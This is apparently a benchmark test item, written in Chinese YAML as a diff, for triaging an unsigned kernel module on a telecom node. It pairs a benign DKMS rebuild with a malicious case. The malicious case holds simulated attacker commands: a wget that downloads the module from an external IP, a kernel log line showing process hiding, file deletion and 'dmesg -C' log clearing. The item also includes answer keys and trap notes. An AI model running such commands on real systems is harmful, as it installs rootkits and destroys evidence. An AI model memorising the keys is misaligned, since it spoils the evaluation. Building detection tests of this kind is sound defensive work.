@@ -1,0 +1,43 @@
+title: 加载了没有签名的内核模块
+asks: 没签名的内核模块在电信设备上很常见，要看来源和加载之后的表现
+attack: [T1547.006, T1014]
+split: holdout
+host: upf-node-03
+clock: 2026-11-18 13:05
+target: {path: /lib/modules/5.10.0-136/extra/nfacc.ko, type: ko}
+common:
+  - {at: 5m, run: 'insmod /lib/modules/5.10.0-136/extra/nfacc.ko', as: root}
+  - {at: 5m, record: 内核日志, says: 'nfacc: module verification failed: signature and/or required key missing - tainting kernel'}
+cases:
+  a:
+    title: 内核升级后自动重新编译的驱动
+    answer: benign
+    why: 由系统自带的驱动重编译机制生成，源码在标准位置，加载后能在模块列表里看到。
+    trap: “签名校验失败”两边都有，自己编译的驱动都会这样。
+    key:
+      - {fact: 由驱动重编译机制生成, text: ['dkms', 'DKMS']}
+      - {fact: 加载后在模块列表里可见, text: ['49152', '/proc/modules']}
+    facts:
+      - {at: 0s, run: '/bin/sh /usr/sbin/dkms autoinstall --kernelver 5.10.0-136', as: root, id: dkms}
+      - {at: 20s, run: 'make -C /lib/modules/5.10.0-136/build M=/var/lib/dkms/nfacc/2.1/build modules', as: root, by: dkms}
+      - {at: 3m, run: 'cp /var/lib/dkms/nfacc/2.1/build/nfacc.ko /lib/modules/5.10.0-136/extra/nfacc.ko', as: root, id: cp, by: dkms}
+      - {at: 3m, file: /lib/modules/5.10.0-136/extra/nfacc.ko, did: create, by: cp, sha: target}
+      - {at: 9m, content: /proc/modules, text: 'nfacc                  49152  2 upf_dp, Live'}
+      - {at: 9m, content: /var/lib/dkms/nfacc/2.1/source/dkms.conf, text: "PACKAGE_NAME=nfacc\nPACKAGE_VERSION=2.1\nAUTOINSTALL=yes"}
+  b:
+    title: 从外部下载，加载后把自己藏起来
+    answer: malicious
+    why: 模块从外部下载，加载后内核日志显示它隐藏了进程，模块列表里也找不到它，操作的人又删了文件、清了日志。
+    key:
+      - {fact: 从外部下载, text: ['203.0.113.33']}
+      - {fact: 加载后隐藏进程, text: ['28811']}
+      - {fact: 事后清掉内核日志, text: ['dmesg -C']}
+    facts:
+      - {at: -2m, run: 'sudo -i', as: appadm, euid: root, id: shell}
+      - {at: 1m, run: 'wget -q http://203.0.113.33/nf.ko -O /lib/modules/5.10.0-136/extra/nfacc.ko', as: root, id: get, by: shell}
+      - {at: 1m, file: /lib/modules/5.10.0-136/extra/nfacc.ko, did: create, by: get, sha: target}
+      - {at: 301s, record: 内核日志, says: 'nfacc: getdents64 hooked, hiding pid 28811'}
+      - {at: 6m, run: 'rm -f /lib/modules/5.10.0-136/extra/nfacc.ko', as: root, id: rm, by: shell}
+      - {at: 6m, file: /lib/modules/5.10.0-136/extra/nfacc.ko, did: delete, by: rm}
+      - {at: 7m, run: 'dmesg -C', as: root, by: shell}
+      - {at: 9m, content: /proc/modules, text: '（列表里没有 nfacc）'}
